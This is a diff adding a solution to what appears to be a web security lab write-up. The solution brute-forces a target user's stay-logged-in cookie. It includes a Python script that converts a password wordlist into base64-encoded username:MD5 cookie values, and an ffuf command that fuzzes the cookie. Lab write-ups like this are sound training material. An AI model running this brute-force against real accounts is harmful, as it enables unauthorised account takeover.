@@ -206,4 +206,42 @@ To solve the lab, brute-force Carlos's cookie to gain access to his "My account"
 
 - Solution
 
+    1. Log in as `wiener:peter` with the `stay-logged-in` checkbox checked.
+    2. Notice the `stay-logged-in` cookie is in the form of `base64(username:md5hash)`.
+    3. Run python script to covert the wordlist into the desirable format for the cookie.
+        ```python
+        import hashlib
+        import base64
+
+        def process_line(line):
+            # Remove newline character and any leading/trailing whitespace
+            word = line.strip()
+            
+            # Calculate MD5 hash of the word
+            md5_hash = hashlib.md5(word.encode()).hexdigest()
+            
+            # Concatenate "carlos:" with the MD5 hash
+            result = f"carlos:{md5_hash}"
+            
+            # Base64 encode the result
+            return base64.b64encode(result.encode()).decode()
+
+        def process_file(input_file, output_file):
+            with open(input_file, 'r') as infile, open(output_file, 'w') as outfile:
+                for line in infile:
+                    processed_line = process_line(line)
+                    outfile.write(processed_line + '\n')
+
+        input_file = 'wordlist.txt'  # Replace with your input file name
+        output_file = 'output.txt'
+
+        process_file(input_file, output_file)
+        print(f"Processed {input_file} and wrote the results to {output_file}")
+        ```
+    4. Select and export (***`x4`***) the raw_request to FUZZ the `stay-logged-in` cookie.
+    5. FUZZzzzzzzzzzzzzzzz
+        ```sh
+        ffuf -request request -w output.txt -fc 302
+        ```
+
 </details>
